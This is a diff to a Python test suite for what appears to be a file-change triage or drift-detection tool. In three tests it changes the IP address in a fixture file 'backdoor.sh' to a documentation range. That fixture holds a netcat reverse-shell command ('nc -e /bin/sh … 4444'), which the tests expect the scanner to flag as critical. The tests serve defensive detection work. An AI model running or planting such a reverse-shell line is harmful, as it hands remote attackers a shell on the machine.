@@ -82,7 +82,7 @@ class TestTriage(Base):
         self.assertTrue(any("request input" in r for r in f.reasons))
 
     def test_reverse_shell_signature(self):
-        self.write("backdoor.sh", "nc -e /bin/sh 10.0.0.1 4444\n")
+        self.write("backdoor.sh", "nc -e /bin/sh 198.51.100.1 4444\n")
         self.assertEqual(self.findings()["backdoor.sh"].severity, "critical")
 
     def test_double_extension(self):
@@ -118,7 +118,7 @@ class TestTriage(Base):
 
     def test_sorted_most_severe_first(self):
         self.write("about.html", "x")
-        self.write("backdoor.sh", "nc -e /bin/sh 10.0.0.1 4444\n")
+        self.write("backdoor.sh", "nc -e /bin/sh 198.51.100.1 4444\n")
         now = snapshot(self.root)
         fs = triage(diff(self.base, now), self.base, now, self.root)
         self.assertEqual(fs[0].path, "backdoor.sh")
@@ -193,7 +193,7 @@ class TestCLIExtras(Base):
 
     def test_on_drift_hook_gets_json(self):
         self.run_cli("init", str(self.root))
-        self.write("backdoor.sh", "nc -e /bin/sh 10.0.0.1 4444\n")
+        self.write("backdoor.sh", "nc -e /bin/sh 198.51.100.1 4444\n")
         sink = self.tmp / "hook.json"
         hook = (
             f'"{sys.executable}" -c "import sys,shutil; shutil.copyfileobj(sys.stdin, open(sys.argv[1], \'w\'))"'
